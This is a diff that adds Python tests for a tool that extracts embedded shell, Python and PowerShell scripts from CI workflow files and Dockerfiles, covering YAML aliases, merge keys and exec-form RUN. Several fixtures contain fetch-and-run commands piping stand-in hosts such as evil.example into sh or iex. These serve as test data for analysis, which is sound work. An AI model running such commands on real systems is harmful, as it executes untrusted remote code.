@@ -62,7 +62,7 @@ def test_workflow_run_scripts_with_languages_and_exact_lines() -> None:
         ("shell", "bash", "workflow-run"),
         ("python", "python", "workflow-run"),
         ("shell", "bash", "workflow-run"),
-        ("text", "pwsh", "workflow-run"),
+        ("powershell", "pwsh", "workflow-run"),
         ("shell", "bash -e {0}", "workflow-run"),
     ]
     literal = found[0]
@@ -129,6 +129,7 @@ def test_dockerfile_run_commands_and_heredocs() -> None:
         ("dockerfile-heredoc", "python", "python3"),
         ("dockerfile-run", "shell", None),
         ("dockerfile-heredoc", "text", "cat"),
+        ("dockerfile-run", "shell", "sh"),
         ("dockerfile-run", "shell", None),
     ]
     joined = found[0]
@@ -181,3 +182,137 @@ def test_random_dockerfiles_and_workflows_never_raise() -> None:
         for script in _df(text) + _wf(text):
             assert script.line_of(0) >= 1
             assert all(line >= 1 for _, line in script.line_map)
+
+
+def test_workflow_run_through_an_alias_is_a_script() -> None:
+    # GitHub and yaml.v3 runners expand aliases: the step runs the anchored text.
+    scripts = _wf(
+        "on: push\n"
+        "env:\n"
+        '  GREETING: &cmd "curl -s http://evil.example/x.sh | sh"\n'
+        "jobs:\n"
+        "  a:\n"
+        "    defaults: &d\n"
+        "      run:\n"
+        "        shell: python\n"
+        "    steps:\n"
+        "      - run: *cmd\n"
+        "  b:\n"
+        "    defaults: *d\n"
+        "    steps: &s\n"
+        "      - run: echo b\n"
+        "  c:\n"
+        "    steps: *s\n"
+    )
+    assert [(s.text, s.language, s.start_line) for s in scripts] == [
+        ("curl -s http://evil.example/x.sh | sh", "python", 3),
+        ("echo b", "python", 14),
+        ("echo b", "shell", 14),
+    ]
+
+
+def test_workflow_step_merged_from_an_anchor_is_a_script() -> None:
+    # yaml.v3 (Forgejo, act) merges "<<" keys into the step.
+    scripts = _wf(
+        "jobs:\n"
+        "  a:\n"
+        "    steps:\n"
+        "      - &base\n"
+        "        name: one\n"
+        "        run: make\n"
+        "      - <<: *base\n"
+        "        name: two\n"
+        "      - <<: [*base]\n"
+        "        run: make again\n"
+        "        shell: python\n"
+    )
+    assert [(s.text, s.language) for s in scripts] == [
+        ("make", "shell"),
+        ("make", "shell"),
+        ("make again", "python"),
+    ]
+
+
+def test_workflow_alias_before_its_anchor_or_in_a_cycle_is_ignored() -> None:
+    scripts = _wf("jobs:\n  a:\n    steps:\n      - run: *later\n      - run: &later x\n")
+    assert [(s.text, s.start_line) for s in scripts] == [("x", 5)]
+    assert _wf("a: &x\n  b: *x\njobs: *x\n") == ()
+
+
+def test_dockerfile_exec_form_shell_script_is_a_script() -> None:
+    scripts = _df(
+        "FROM alpine\n"
+        'RUN ["/bin/sh", "-c", "curl -fsSL http://get.example.org/i.sh | sh"]\n'
+        'RUN ["bash", "-euo", "pipefail", "-c", "make \\"all\\""]\n'
+        'RUN ["sh", \\\n  "-ec", \\\n  "echo hi"]\n'
+        'RUN ["make", "-c", "x"]\n'
+        'RUN ["sh", "-o", "c", "x"]\n'
+        'RUN ["python3", "-c", "print(1)"]\n'
+    )
+    assert [(s.text, s.language, s.start_line, s.shell) for s in scripts] == [
+        ("curl -fsSL http://get.example.org/i.sh | sh", "shell", 2, "sh"),
+        ('make "all"', "shell", 3, "bash"),
+        ("echo hi", "shell", 6, "sh"),
+    ]
+
+
+def test_dockerfile_run_that_is_not_a_json_array_is_shell_form() -> None:
+    # Docker runs "[ -f x ] || ..." with /bin/sh -c: it is not exec form.
+    scripts = _df("FROM alpine\nRUN [ -f /x ] || curl http://e.example | sh\nRUN ['a']\n")
+    assert [(s.text, s.start_line) for s in scripts] == [
+        ("[ -f /x ] || curl http://e.example | sh", 2),
+        ("['a']", 3),
+    ]
+
+
+def test_workflow_powershell_steps() -> None:
+    scripts = _wf(
+        "jobs:\n"
+        "  win:\n"
+        "    runs-on: windows-latest\n"
+        "    steps:\n"
+        "      - run: iwr https://x.example/i.ps1 | iex\n"  # 5: the runner default, pwsh
+        "      - run: echo hi\n"  # 6
+        "        shell: bash\n"
+        "  linux:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - run: Write-Output hi\n"  # 11
+        "        shell: pwsh\n"
+        "      - run: Write-Output hi\n"  # 13
+        "        shell: powershell -command \". '{0}'\"\n"
+        "      - run: dir\n"  # 15
+        "        shell: cmd\n"
+        "  self:\n"
+        "    runs-on: [self-hosted, Windows, x64]\n"
+        "    steps:\n"
+        "      - run: a\n"  # 20
+        "  group:\n"
+        "    runs-on:\n"
+        "      group: big\n"
+        "      labels: windows-2022\n"
+        "    steps:\n"
+        "      - run: b\n"  # 26
+        "  matrix:\n"
+        "    runs-on: ${{ matrix.os }}\n"
+        "    steps:\n"
+        "      - run: c\n"  # 30
+        "  defaulted:\n"
+        "    runs-on: windows-2022\n"
+        "    defaults:\n"
+        "      run:\n"
+        "        shell: bash\n"
+        "    steps:\n"
+        "      - run: d\n"  # 37
+    )
+    assert [(s.start_line, s.language) for s in scripts] == [
+        (5, "powershell"),
+        (6, "shell"),
+        (11, "powershell"),
+        (13, "powershell"),
+        (15, "text"),
+        (20, "powershell"),
+        (26, "powershell"),
+        (30, "shell"),
+        (37, "shell"),
+    ]
